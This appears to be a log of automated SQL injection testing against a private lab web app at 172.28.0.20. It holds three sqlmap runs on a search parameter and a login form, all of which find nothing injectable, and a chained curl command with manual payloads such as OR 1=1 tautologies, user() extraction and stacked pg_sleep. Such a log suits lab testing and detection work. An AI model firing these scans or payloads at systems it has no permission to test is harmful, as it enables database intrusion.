@@ -1,0 +1,299 @@
+### [1] sqlmap_error_and_time (exit 0)
+$ timeout 150 sqlmap --batch --flush-session --level 3 --risk 2 --technique ET -u 'http://172.28.0.20:8080/search?q=salmon'
+___
+       __H__
+ ___ ___[.]_____ ___ ___  {1.7.2#stable}
+|_ -| . [']     | .'| . |
+|___|_  [,]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 08:03:42 /2026-12-14/
+
+[1/1] URL:
+GET http://172.28.0.20:8080/search?q=salmon
+do you want to test this URL? [Y/n/q]
+> Y
+[08:03:42] [INFO] testing URL 'http://172.28.0.20:8080/search?q=salmon'
+[08:03:42] [INFO] using '/root/.local/share/sqlmap/output/results-12142026_0803am.csv' as the CSV results file in multiple targets mode
+[08:03:42] [INFO] testing connection to the target URL
+[08:03:42] [INFO] checking if the target is protected by some kind of WAF/IPS
+[08:03:42] [WARNING] heuristic (basic) test shows that GET parameter 'q' might not be injectable
+[08:03:42] [INFO] testing for SQL injection on GET parameter 'q'
+[08:03:42] [INFO] testing 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[08:03:42] [WARNING] reflective value(s) found and filtering out
+[08:03:43] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[08:03:43] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)'
+[08:03:43] [INFO] testing 'MySQL >= 4.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[08:03:43] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[08:03:43] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[08:03:44] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (CONVERT)'
+[08:03:44] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (CONCAT)'
+[08:03:44] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[08:03:44] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (UTL_INADDR.GET_HOST_ADDRESS)'
+[08:03:45] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)'
+[08:03:45] [INFO] testing 'Firebird AND error-based - WHERE or HAVING clause'
+[08:03:45] [INFO] testing 'MonetDB AND error-based - WHERE or HAVING clause'
+[08:03:45] [INFO] testing 'Vertica AND error-based - WHERE or HAVING clause'
+[08:03:46] [INFO] testing 'IBM DB2 AND error-based - WHERE or HAVING clause'
+[08:03:46] [INFO] testing 'MySQL >= 5.1 error-based - PROCEDURE ANALYSE (EXTRACTVALUE)'
+[08:03:46] [INFO] testing 'MySQL >= 5.0 error-based - Parameter replace (FLOOR)'
+[08:03:46] [INFO] testing 'MySQL >= 5.1 error-based - Parameter replace (EXTRACTVALUE)'
+[08:03:46] [INFO] testing 'PostgreSQL error-based - Parameter replace'
+[08:03:46] [INFO] testing 'Microsoft SQL Server/Sybase error-based - Parameter replace'
+[08:03:46] [INFO] testing 'Oracle error-based - Parameter replace'
+[08:03:46] [INFO] testing 'MySQL >= 5.1 error-based - ORDER BY, GROUP BY clause (EXTRACTVALUE)'
+[08:03:46] [INFO] testing 'MySQL >= 4.1 error-based - ORDER BY, GROUP BY clause (FLOOR)'
+[08:03:46] [INFO] testing 'PostgreSQL error-based - ORDER BY, GROUP BY clause'
+[08:03:46] [INFO] testing 'Microsoft SQL Server/Sybase error-based - Stacking (EXEC)'
+[08:03:46] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[08:03:46] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (SLEEP)'
+[08:03:47] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (SLEEP - comment)'
+[08:03:47] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP - comment)'
+[08:03:47] [INFO] testing 'MySQL < 5.0.12 AND time-based blind (BENCHMARK)'
+[08:03:47] [INFO] testing 'MySQL > 5.0.12 AND time-based blind (heavy query)'
+[08:03:47] [INFO] testing 'MySQL >= 5.0.12 RLIKE time-based blind'
+[08:03:47] [INFO] testing 'MySQL >= 5.0.12 RLIKE time-based blind (query SLEEP)'
+[08:03:47] [INFO] testing 'MySQL AND time-based blind (ELT)'
+[08:03:47] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[08:03:48] [INFO] testing 'PostgreSQL AND time-based blind (heavy query)'
+[08:03:48] [INFO] testing 'Microsoft SQL Server/Sybase time-based blind (IF)'
+[08:03:48] [INFO] testing 'Microsoft SQL Server/Sybase AND time-based blind (heavy query)'
+[08:03:48] [INFO] testing 'Oracle AND time-based blind'
+[08:03:48] [INFO] testing 'Oracle AND time-based blind (heavy query)'
+[08:03:48] [INFO] testing 'IBM DB2 AND time-based blind (heavy query)'
+[08:03:49] [INFO] testing 'SQLite > 2.0 AND time-based blind (heavy query)'
+[08:03:49] [INFO] testing 'Informix AND time-based blind (heavy query)'
+[08:03:49] [INFO] testing 'MySQL >= 5.1 time-based blind (heavy query) - PROCEDURE ANALYSE (EXTRACTVALUE)'
+[08:03:49] [INFO] testing 'MySQL >= 5.0.12 time-based blind - Parameter replace'
+[08:03:49] [INFO] testing 'MySQL >= 5.0.12 time-based blind - Parameter replace (substraction)'
+[08:03:49] [INFO] testing 'PostgreSQL > 8.1 time-based blind - Parameter replace'
+[08:03:49] [INFO] testing 'Oracle time-based blind - Parameter replace (DBMS_LOCK.SLEEP)'
+[08:03:49] [INFO] testing 'Oracle time-based blind - Parameter replace (DBMS_PIPE.RECEIVE_MESSAGE)'
+[08:03:49] [INFO] testing 'MySQL >= 5.0.12 time-based blind - ORDER BY, GROUP BY clause'
+[08:03:49] [INFO] testing 'PostgreSQL > 8.1 time-based blind - ORDER BY, GROUP BY clause'
+[08:03:49] [INFO] testing 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_LOCK.SLEEP)'
+[08:03:49] [INFO] testing 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_PIPE.RECEIVE_MESSAGE)'
+[08:03:49] [WARNING] GET parameter 'q' does not seem to be injectable
+[08:03:49] [WARNING] heuristic (basic) test shows that parameter 'User-Agent' might not be injectable
+[08:03:49] [INFO] testing for SQL injection on parameter 'User-Agent'
+[08:03:49] [INFO] testing 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[08:03:49] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[08:03:49] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)'
+[08:03:49] [INFO] testing 'MySQL >= 4.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[08:03:50] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[08:03:50] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[08:03:50] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (CONVERT)'
+[08:03:50] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (CONCAT)'
+[08:03:50] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[08:03:50] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (UTL_INADDR.GET_HOST_ADDRESS)'
+[08:03:50] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)'
+[08:03:50] [INFO] testing 'Firebird AND error-based - WHERE or HAVING clause'
+[08:03:50] [INFO] testing 'MonetDB AND error-based - WHERE or HAVING clause'
+[08:03:50] [INFO] testing 'Vertica AND error-based - WHERE or HAVING clause'
+[08:03:50] [INFO] testing 'IBM DB2 AND error-based - WHERE or HAVING clause'
+[08:03:50] [INFO] testing 'MySQL >= 5.1 error-based - PROCEDURE ANALYSE (EXTRACTVALUE)'
+[08:03:51] [INFO] testing 'MySQL >= 5.0 error-based - Parameter replace (FLOOR)'
+[08:03:51] [INFO] testing 'MySQL >= 5.1 error-based - Parameter replace (EXTRACTVALUE)'
+[08:03:51] [INFO] testing 'PostgreSQL error-based - Parameter replace'
+[08:03:51] [INFO] testing 'Microsoft SQL Server/Sybase error-based - Parameter replace'
+[08:03:51] [INFO] testing 'Oracle error-based - Parameter replace'
+[08:03:51] [INFO] testing 'MySQL >= 5.1 error-based - ORDER BY, GROUP BY clause (EXTRACTVALUE)'
+[08:03:51] [INFO] testing 'MySQL >= 4.1 error-based - ORDER BY, GROUP BY clause (FLOOR)'
+[08:03:51] [INFO] testing 'PostgreSQL error-based - ORDER BY, GROUP BY clause'
+[08:03:51] [INFO] testing 'Microsoft SQL Server/Sybase error-based - Stacking (EXEC)'
+[08:03:51] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[08:03:51] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (SLEEP)'
+[08:03:51] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (SLEEP - comment)'
+[08:03:51] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP - comment)'
+[08:03:51] [INFO] testing 'MySQL < 5.0.12 AND time-based blind (BENCHMARK)'
+[08:03:51] [INFO] testing 'MySQL > 5.0.12 AND time-based blind (heavy query)'
+[08:03:51] [INFO] testing 'MySQL >= 5.0.12 RLIKE time-based blind'
+[08:03:51] [INFO] testing 'MySQL >= 5.0.12 RLIKE time-based blind (query SLEEP)'
+[08:03:51] [INFO] testing 'MySQL AND time-based blind (ELT)'
+[08:03:51] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[08:03:51] [INFO] testing 'PostgreSQL AND time-based blind (heavy query)'
+[08:03:51] [INFO] testing 'Microsoft SQL Server/Sybase time-based blind (IF)'
+[08:03:51] [INFO] testing 'Microsoft SQL Server/Sybase AND time-based blind (heavy query)'
+[08:03:52] [INFO] testing 'Oracle AND time-based blind'
+[08:03:52] [INFO] testing 'Oracle AND time-based blind (heavy query)'
+[08:03:52] [INFO] testing 'IBM DB2 AND time-based blind (heavy query)'
+[08:03:52] [INFO] testing 'SQLite > 2.0 AND time-based blind (heavy query)'
+[08:03:52] [INFO] testing 'Informix AND time-based blind (heavy query)'
+[08:03:52] [INFO] testing 'MySQL >= 5.1 time-based blind (heavy query) - PROCEDURE ANALYSE (EXTRACTVALUE)'
+[08:03:52] [INFO] testing 'MySQL >= 5.0.12 time-based blind - Parameter replace'
+[08:03:52] [INFO] testing 'MySQL >= 5.0.12 time-based blind - Parameter replace (substraction)'
+[08:03:52] [INFO] testing 'PostgreSQL > 8.1 time-based blind - Parameter replace'
+[08:03:52] [INFO] testing 'Oracle time-based blind - Parameter replace (DBMS_LOCK.SLEEP)'
+[08:03:52] [INFO] testing 'Oracle time-based blind - Parameter replace (DBMS_PIPE.RECEIVE_MESSAGE)'
+[08:03:52] [INFO] testing 'MySQL >= 5.0.12 time-based blind - ORDER BY, GROUP BY clause'
+[08:03:52] [INFO] testing 'PostgreSQL > 8.1 time-based blind - ORDER BY, GROUP BY clause'
+[08:03:52] [INFO] testing 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_LOCK.SLEEP)'
+[08:03:52] [INFO] testing 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_PIPE.RECEIVE_MESSAGE)'
+[08:03:52] [WARNING] parameter 'User-Agent' does not seem to be injectable
+[08:03:52] [WARNING] heuristic (basic) test shows that parameter 'Referer' might not be injectable
+[08:03:52] [INFO] testing for SQL injection on parameter 'Referer'
+[08:03:52] [INFO] testing 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[08:03:52] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[08:03:52] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)'
+[08:03:52] [INFO] testing 'MySQL >= 4.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[08:03:52] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'
+[08:03:52] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)'
+[08:03:52] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (CONVERT)'
+[08:03:53] [INFO] testing 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (CONCAT)'
+[08:03:53] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (XMLType)'
+[08:03:53] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (UTL_INADDR.GET_HOST_ADDRESS)'
+[08:03:53] [INFO] testing 'Oracle AND error-based - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)'
+[08:03:53] [INFO] testing 'Firebird AND error-based - WHERE or HAVING clause'
+[08:03:53] [INFO] testing 'MonetDB AND error-based - WHERE or HAVING clause'
+[08:03:53] [INFO] testing 'Vertica AND error-based - WHERE or HAVING clause'
+[08:03:53] [INFO] testing 'IBM DB2 AND error-based - WHERE or HAVING clause'
+[08:03:53] [INFO] testing 'MySQL >= 5.1 error-based - PROCEDURE ANALYSE (EXTRACTVALUE)'
+[08:03:53] [INFO] testing 'MySQL >= 5.0 error-based - Parameter replace (FLOOR)'
+[08:03:53] [INFO] testing 'MySQL >= 5.1 error-based - Parameter replace (EXTRACTVALUE)'
+[08:03:53] [INFO] testing 'PostgreSQL error-based - Parameter replace'
+[08:03:53] [INFO] testing 'Microsoft SQL Server/Sybase error-based - Parameter replace'
+[08:03:53] [INFO] testing 'Oracle error-based - Parameter replace'
+[08:03:53] [INFO] testing 'MySQL >= 5.1 error-based - ORDER BY, GROUP BY clause (EXTRACTVALUE)'
+[08:03:53] [INFO] testing 'MySQL >= 4.1 error-based - ORDER BY, GROUP BY clause (FLOOR)'
+[08:03:53] [INFO] testing 'PostgreSQL error-based - ORDER BY, GROUP BY clause'
+[08:03:53] [INFO] testing 'Microsoft SQL Server/Sybase error-based - Stacking (EXEC)'
+[08:03:53] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+[08:03:53] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (SLEEP)'
+[08:03:53] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (SLEEP - comment)'
+[08:03:54] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP - comment)'
+[08:03:54] [INFO] testing 'MySQL < 5.0.12 AND time-based blind (BENCHMARK)'
+[08:03:54] [INFO] testing 'MySQL > 5.0.12 AND time-based blind (heavy query)'
+[08:03:54] [INFO] testing 'MySQL >= 5.0.12 RLIKE time-based blind'
+[08:03:54] [INFO] testing 'MySQL >= 5.0.12 RLIKE time-based blind (query SLEEP)'
+[08:03:54] [INFO] testing 'MySQL AND time-based blind (ELT)'
+[08:03:54] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[08:03:54] [INFO] testing 'PostgreSQL AND time-based blind (heavy query)'
+[08:03:54] [INFO] testing 'Microsoft SQL Server/Sybase time-based blind (IF)'
+[08:03:54] [INFO] testing 'Microsoft SQL Server/Sybase AND time-based blind (heavy query)'
+[08:03:54] [INFO] testing 'Oracle AND time-based blind'
+[08:03:54] [INFO] testing 'Oracle AND time-based blind (heavy query)'
+[08:03:54] [INFO] testing 'IBM DB2 AND time-based blind (heavy query)'
+[08:03:54] [INFO] testing 'SQLite > 2.0 AND time-based blind (heavy query)'
+[08:03:55] [INFO] testing 'Informix AND time-based blind (heavy query)'
+[08:03:55] [INFO] testing 'MySQL >= 5.1 time-based blind (heavy query) - PROCEDURE ANALYSE (EXTRACTVALUE)'
+[08:03:55] [INFO] testing 'MySQL >= 5.0.12 time-based blind - Parameter replace'
+[08:03:55] [INFO] testing 'MySQL >= 5.0.12 time-based blind - Parameter replace (substraction)'
+[08:03:55] [INFO] testing 'PostgreSQL > 8.1 time-based blind - Parameter replace'
+[08:03:55] [INFO] testing 'Oracle time-based blind - Parameter replace (DBMS_LOCK.SLEEP)'
+[08:03:55] [INFO] testing 'Oracle time-based blind - Parameter replace (DBMS_PIPE.RECEIVE_MESSAGE)'
+[08:03:55] [INFO] testing 'MySQL >= 5.0.12 time-based blind - ORDER BY, GROUP BY clause'
+[08:03:55] [INFO] testing 'PostgreSQL > 8.1 time-based blind - ORDER BY, GROUP BY clause'
+[08:03:55] [INFO] testing 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_LOCK.SLEEP)'
+[08:03:55] [INFO] testing 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_PIPE.RECEIVE_MESSAGE)'
+[08:03:55] [WARNING] parameter 'Referer' does not seem to be injectable
+[08:03:55] [ERROR] all tested parameters do not appear to be injectable. Try to increase values for '--level'/'--risk' options if you wish to perform more tests. Rerun without providing the option '--technique'. If you suspect that there is some kind of protection mechanism involved (e.g. WAF) maybe you could try to use option '--tamper' (e.g. '--tamper=space2comment') and/or switch '--random-agent', skipping to the next target
+[08:03:55] [INFO] you can find results of scanning in multiple targets mode inside the CSV file '/root/.local/share/sqlmap/output/results-12142026_0803am.csv'
+[08:03:55] [WARNING] your sqlmap version is outdated
+
+[*] ending @ 08:03:55 /2026-12-14/
+
+### [2] sqlmap_randomcase_charencode (exit 0)
+$ timeout 150 sqlmap --batch --flush-session --level 2 --risk 1 --technique BU --tamper randomcase,charencode -u 'http://172.28.0.20:8080/search?q=curry'
+___
+       __H__
+ ___ ___[)]_____ ___ ___  {1.7.2#stable}
+|_ -| . ["]     | .'| . |
+|___|_  [)]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 08:04:10 /2026-12-14/
+
+[08:04:10] [INFO] loading tamper module 'randomcase'
+[08:04:10] [INFO] loading tamper module 'charencode'
+[1/1] URL:
+GET http://172.28.0.20:8080/search?q=curry
+do you want to test this URL? [Y/n/q]
+> Y
+[08:04:10] [INFO] testing URL 'http://172.28.0.20:8080/search?q=curry'
+[08:04:10] [INFO] flushing session file
+[08:04:10] [INFO] using '/root/.local/share/sqlmap/output/results-12142026_0804am.csv' as the CSV results file in multiple targets mode
+[08:04:10] [INFO] testing connection to the target URL
+[08:04:10] [INFO] checking if the target is protected by some kind of WAF/IPS
+[08:04:10] [INFO] testing if the target URL content is stable
+[08:04:11] [INFO] target URL content is stable
+[08:04:11] [INFO] testing if GET parameter 'q' is dynamic
+[08:04:11] [INFO] GET parameter 'q' appears to be dynamic
+[08:04:11] [WARNING] heuristic (basic) test shows that GET parameter 'q' might not be injectable
+[08:04:11] [INFO] testing for SQL injection on GET parameter 'q'
+[08:04:11] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[08:04:11] [WARNING] reflective value(s) found and filtering out
+[08:04:11] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)'
+[08:04:11] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (comment)'
+[08:04:11] [INFO] testing 'MySQL RLIKE boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause'
+[08:04:11] [INFO] testing 'PostgreSQL AND boolean-based blind - WHERE or HAVING clause (CAST)'
+[08:04:11] [INFO] testing 'Oracle AND boolean-based blind - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)'
+[08:04:11] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[08:04:12] [INFO] testing 'Boolean-based blind - Parameter replace (DUAL)'
+[08:04:12] [INFO] testing 'Boolean-based blind - Parameter replace (CASE)'
+[08:04:12] [INFO] testing 'MySQL >= 5.0 boolean-based blind - ORDER BY, GROUP BY clause'
+[08:04:12] [INFO] testing 'PostgreSQL boolean-based blind - ORDER BY, GROUP BY clause'
+it is recommended to perform only basic UNION tests if there is not at least one other (potential) technique found. Do you want to reduce the number of requests? [Y/n] Y
+[08:04:12] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[08:04:12] [INFO] testing 'MySQL UNION query (NULL) - 1 to 10 columns'
+[08:04:12] [WARNING] GET parameter 'q' does not seem to be injectable
+[08:04:12] [ERROR] all tested parameters do not appear to be injectable. Try to increase values for '--level'/'--risk' options if you wish to perform more tests. Rerun without providing the option '--technique', skipping to the next target
+[08:04:12] [INFO] you can find results of scanning in multiple targets mode inside the CSV file '/root/.local/share/sqlmap/output/results-12142026_0804am.csv'
+[08:04:12] [WARNING] your sqlmap version is outdated
+
+[*] ending @ 08:04:12 /2026-12-14/
+
+### [3] sqlmap_login_form (exit 0)
+$ timeout 150 sqlmap --batch --flush-session --level 1 --risk 1 --technique BU --data 'username=admin&password=secret' -u 'http://172.28.0.20:8080/login'
+___
+       __H__
+ ___ ___[']_____ ___ ___  {1.7.2#stable}
+|_ -| . [']     | .'| . |
+|___|_  [.]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 08:04:27 /2026-12-14/
+
+[1/1] URL:
+GET http://172.28.0.20:8080/login
+POST data: username=admin&password=secret
+do you want to test this URL? [Y/n/q]
+> Y
+[08:04:27] [INFO] testing URL 'http://172.28.0.20:8080/login'
+[08:04:27] [INFO] flushing session file
+[08:04:27] [INFO] using '/root/.local/share/sqlmap/output/results-12142026_0804am.csv' as the CSV results file in multiple targets mode
+[08:04:27] [INFO] testing connection to the target URL
+[08:04:27] [INFO] checking if the target is protected by some kind of WAF/IPS
+[08:04:27] [INFO] testing if the target URL content is stable
+[08:04:28] [INFO] target URL content is stable
+[08:04:28] [INFO] testing if POST parameter 'username' is dynamic
+[08:04:28] [WARNING] POST parameter 'username' does not appear to be dynamic
+[08:04:28] [WARNING] heuristic (basic) test shows that POST parameter 'username' might not be injectable
+[08:04:28] [INFO] testing for SQL injection on POST parameter 'username'
+[08:04:28] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[08:04:28] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+it is recommended to perform only basic UNION tests if there is not at least one other (potential) technique found. Do you want to reduce the number of requests? [Y/n] Y
+[08:04:28] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[08:04:28] [WARNING] POST parameter 'username' does not seem to be injectable
+[08:04:28] [INFO] testing if POST parameter 'password' is dynamic
+[08:04:28] [WARNING] POST parameter 'password' does not appear to be dynamic
+[08:04:28] [WARNING] heuristic (basic) test shows that POST parameter 'password' might not be injectable
+[08:04:28] [INFO] testing for SQL injection on POST parameter 'password'
+[08:04:28] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[08:04:28] [INFO] testing 'Boolean-based blind - Parameter replace (original value)'
+[08:04:28] [INFO] testing 'Generic UNION query (NULL) - 1 to 10 columns'
+[08:04:28] [WARNING] POST parameter 'password' does not seem to be injectable
+[08:04:28] [ERROR] all tested parameters do not appear to be injectable. Try to increase values for '--level'/'--risk' options if you wish to perform more tests. Rerun without providing the option '--technique'. If you suspect that there is some kind of protection mechanism involved (e.g. WAF) maybe you could try to use option '--tamper' (e.g. '--tamper=space2comment') and/or switch '--random-agent', skipping to the next target
+[08:04:28] [INFO] you can find results of scanning in multiple targets mode inside the CSV file '/root/.local/share/sqlmap/output/results-12142026_0804am.csv'
+[08:04:28] [WARNING] your sqlmap version is outdated
+
+[*] ending @ 08:04:28 /2026-12-14/
+
+### [4] sql_injection_manual_2 (exit 0)
+$ curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q='"'"') OR ('"'"'1'"'"'='"'"'1' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=1 ORDER BY 3--' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=admin'"'"'/*' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=1'"'"' || '"'"'1'"'"'='"'"'1' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=1 HAVING 1=1--' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q='"'"' OR 1 IN (SELECT 1)--' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=1 AND ASCII(SUBSTRING(user(),1,1))>64' http://172.28.0.20:8080/search && curl -s -o /dev/null --max-time 10 --get --data-urlencode 'q=1;SELECT pg_sleep(5)' http://172.28.0.20:8080/search
+
